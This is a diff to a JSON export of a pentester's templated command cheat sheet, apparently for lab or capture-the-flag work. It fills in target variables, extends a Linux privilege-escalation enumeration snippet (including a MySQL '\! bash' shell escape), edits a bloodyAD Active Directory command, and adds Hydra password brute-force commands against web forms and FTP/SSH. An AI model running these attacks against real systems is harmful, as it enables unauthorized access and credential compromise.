@@ -13,13 +13,13 @@
       "attacker_ip": "10.10.14.5",
       "http_port": "",
       "base_url": "",
-      "http_path": "",
-      "http_param": "",
-      "request_file": "",
+      "http_path": "/login",
+      "http_param": "username",
+      "request_file": "req.txt",
       "proxy_port": "",
       "username": "epke",
       "target_user": "administrator",
-      "users_file": "",
+      "users_file": "users.txt",
       "pass_wordlist": "/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt",
       "hash_file": "",
       "file_wordlist": "/usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt",
@@ -37,7 +37,7 @@
       "pivot_ip": "",
       "pivot_user": "",
       "tunnel_port": "11601",
-      "service_port": "",
+      "service_port": "2121",
       "dns_server": "",
       "snmp_wordlist": "/usr/share/seclists/Discovery/SNMP/snmp.txt",
       "file_extensions": "",
@@ -621,7 +621,7 @@
         "section": "linux-enumeration",
         "title": "Misc",
         "description": "",
-        "command": "# Internal services on localhost\nss -tulnp | grep 127.0.0.1\n# Port forward to access: ssh -L 8080:127.0.0.1:8080 {{username}}@{{ip}}\n\n# Password reuse - try found passwords as root\nsu - root\n\n# MySQL running as root\nmysql -u root -p\n\\! bash\n\n# Screen sessions\nscreen -ls\nscreen -r <session>\n\n# tmux sessions\ntmux ls\ntmux attach -t <session>\n\n# systemctl timers\nsystemctl list-timers\n\n# Forgotten passwords\nenv\nexport\n\n# Open ports\nnetstat -nlpt\nss -nlpt\n\n# root proccesses\nps aux | grep root"
+        "command": "# Internal services on localhost\nss -tulnp | grep 127.0.0.1\n# Port forward to access: ssh -L 8080:127.0.0.1:8080 {{username}}@{{ip}}\n\n# Password reuse - try found passwords as root\nsu - root\n\n# MySQL running as root\nmysql -u root -p\n\\! bash\n\n# Screen sessions\nscreen -ls\nscreen -r <session>\n\n# tmux sessions\ntmux ls\ntmux attach -t <session>\n\n# systemctl timers\nsystemctl list-timers\nsystemctl list-units --type=path --all --no-pager\n\n# Forgotten passwords\nenv\nexport\n\n# Open ports\nnetstat -nlpt\nss -nlpt\n\n# root proccesses\nps aux | grep root"
       },
       {
         "id": "custom-1793559772776-qhf0oq",
@@ -782,9 +782,16 @@
         "section": "active-directory",
         "title": "BloodyAD",
         "description": "Ver as opções do bloodyad",
-        "command": "bloodyad -d {{domain}} -u {{username}} -p '{{password}}' -H {{dc_domain}} -i {{dns_server}} -h\n\n# para usar opções como set password, add groupmember, get writeable"
+        "command": "bloodyad -d {{domain}} -u {{username}} -p '{{password}}' -H {{target_host}} -i {{dns_server}} -h\n\n# para usar opções como set password, add groupmember, get writeable"
+      },
+      {
+        "id": "custom-1795811432668-5dy227",
+        "title": "Password Brute Force",
+        "description": "Diversos ataques usando hydra.",
+        "section": "web-application",
+        "command": "# HTTPS POST\nhydra -L '{{users_file}}' -p '{{password}}' {{domain}} https-post-form \"{{http_path}}:{{http_param}}=^USER^&password=^PASS^:F=Incorrect\"\n\n# HTTP GET\nhydra -l {{username}} -P '{{pass_wordlist}}' {{domain}} http-get {{http_path}}\n\n# FTP / SSH / outros serviços\nhydra -l {{username}} -P '{{pass_wordlist}}' ftp://{{domain}} -s {{service_port}}"
       }
     ]
   },
-  "exportedAt": "2026-11-19T22:40:17.042Z"
+  "exportedAt": "2026-11-27T21:00:53.910Z"
 }
